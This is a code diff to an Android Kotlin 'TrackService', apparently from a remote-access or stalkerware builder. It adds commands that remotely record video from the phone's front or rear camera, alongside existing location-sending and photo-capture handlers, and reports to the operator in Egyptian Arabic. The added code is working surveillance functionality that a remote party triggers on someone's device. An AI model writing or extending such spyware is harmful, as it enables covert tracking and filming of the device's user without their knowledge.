@@ -686,6 +686,35 @@ class TrackService : Service() {
                     t.sendLocation(lat, lon, "https://maps.google.com/?q=$lat,$lon")
                 }
             }
+            "vid", "video", "vidback" -> {
+                // Video: the front camera by default, the rear one on request.
+                val rear = cmd == "vidback"
+                prefs().edit().putString("cam_face", if (rear) "rear" else "front").apply()
+                val seconds = (parts.getOrNull(1)?.toIntOrNull() ?: 20).coerceIn(5, 60)
+                val started = System.currentTimeMillis()
+                prefs().edit().putLong("capture_started", started).apply()
+                Thread {
+                    t.sendText("وصل الأمر، بسجّل " + seconds + " ثانية فيديو من الكاميرا " + (if (rear) "الخلفية" else "الأمامية") + "…")
+                }.start()
+                if (!brokerCapture("com.hellbuilder.app.modules.remotecamera.CameraService", "video", seconds)) {
+                    sendAction("com.hellbuilder.app.modules.remotecamera.CameraService", "video", "seconds", seconds)
+                }
+                Thread {
+                    try {
+                        Thread.sleep((seconds + 30) * 1000L)
+                    } catch (e: Exception) {
+                    }
+                    val done = try {
+                        java.io.File(filesDir, "capture_done").readText().trim().toLongOrNull() ?: 0L
+                    } catch (e: Exception) {
+                        0L
+                    }
+                    if (done < started) {
+                        val err = prefs().getString("module_error_remotecamera", "") ?: ""
+                        t.sendText("الأمر وصل ومفيش رد. " + (if (err.isNotEmpty()) err else "الفيديو مجاش في " + (seconds + 30) + " ثانية."))
+                    }
+                }.start()
+            }
             "photo", "cam" -> {
                 // Front by default; /photo rear for a scene.
                 val face = (parts.getOrNull(1) ?: "").lowercase()
